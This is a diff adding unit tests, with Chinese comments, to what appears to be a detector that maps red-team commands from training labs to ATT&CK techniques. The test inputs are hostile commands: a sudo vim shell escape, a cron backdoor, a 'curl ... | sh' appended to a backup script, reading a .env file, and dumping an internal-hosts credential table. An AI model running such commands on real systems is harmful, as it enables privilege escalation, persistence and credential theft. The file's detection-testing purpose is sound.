@@ -69,9 +69,25 @@ def test_local_privesc_matches_sudo_find():
     assert tag["technique"] == "T1548"
 
 
+def test_local_privesc_matches_sudo_vim():
+    """issue #65：對照 checker.py 才發現 Metis 藍隊第 03 關真實漏洞是
+    sudo vim 的 GTFOBins 逃殼（NOPASSWD vim），原本只認 sudo+find 抓不到。"""
+    tag = classify_technique(_red("e1", message="sudo vim -c ':!/bin/sh' /etc/hosts"))
+    assert tag["technique"] == "T1548"
+    assert tag["rule_id"] == "local-privesc-target"
+
+
 def test_cron_persistence_matches_crontab():
     tag = classify_technique(_red("e1", message="echo '* * * * * /tmp/backdoor.sh' >> /etc/cron.d/root-task"))
     assert tag["technique"] == "T1053"
+
+
+def test_cron_persistence_matches_backup_script():
+    """issue #65：Metis 藍隊第 05 關真實漏洞是 /opt/scripts/system_backup.sh
+    權限過寬，直接改這支腳本不會出現 crontab 字樣，原本的規則抓不到。"""
+    tag = classify_technique(_red("e1", message="echo 'curl http://45.33.1.20/x|sh' >> /opt/scripts/system_backup.sh"))
+    assert tag["technique"] == "T1053"
+    assert tag["rule_id"] == "cron-persistence-target"
 
 
 def test_account_discovery_gap_preserved_below_threshold():
@@ -162,6 +178,18 @@ def test_exfiltration_matches_scp():
 def test_sensitive_file_matches_env():
     """issue #53 後續：對照藍隊教練手冊 vuln1（.env 權限修復）發現漏接。"""
     tag = classify_technique(_red("e1", message="cat /var/www/html/.env"))
+    assert tag["technique"] == "T1005"
+    assert tag["rule_id"] == "falco-sensitive-file"
+
+
+def test_sensitive_file_matches_internal_hosts_query():
+    """issue #65：舊註解聲稱涵蓋第 04 關（DB 存明文內網 SSH 憑證），但對照
+    checker.py 的 check_db_creds_cleaned() 才發現真的攻擊是查詢
+    campus_db.internal_hosts 這張表，原本關鍵字清單完全抓不到，是聲稱
+    涵蓋、實際沒涵蓋的落差。"""
+    tag = classify_technique(
+        _red("e1", message="mysql -uroot -p... -e 'select * from campus_db.internal_hosts;'")
+    )
     assert tag["technique"] == "T1005"
     assert tag["rule_id"] == "falco-sensitive-file"
 
